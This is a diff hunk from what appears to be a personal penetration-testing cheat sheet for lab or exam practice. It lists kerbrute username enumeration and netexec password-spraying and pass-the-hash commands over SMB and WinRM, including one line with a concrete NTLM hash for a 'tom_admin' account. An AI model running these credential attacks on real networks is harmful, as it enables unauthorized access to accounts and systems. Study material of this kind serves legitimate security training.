@@ -153,7 +153,7 @@ or  when you don't have user info
 kerbrute  -domain hokkaido-aerospace.com -dc-ip 192.168.184.40 -users /usr/share/seclists/Usernames/xato-net-10-million-usernames.txt -t 100
 
 #### Use username, password or hash info (Should try BOTH with and without --local-auth)
-`netexec smb 10.10.166.20-28 -d offsec.exam -u username -H :<NTML hash>  --continue-on-success`
+`netexec winrm 10.10.167.140-142 -u 'tom_admin' -H '4979d69d4ca66955c075c41cf45f24dc' --continue-on-success （不需要指定domain也可以，会用默认的domain）`
 `netexec smb 192.168.1.0-28 -u username -p password --continue-on-success`
 `netexec winrm 192.168.1.0-28 -u username -p password --local-auth`
 `netexec smb 192.168.1.0-28 -u ~/file_containing_usernames -p ~/file_containing_passwords `
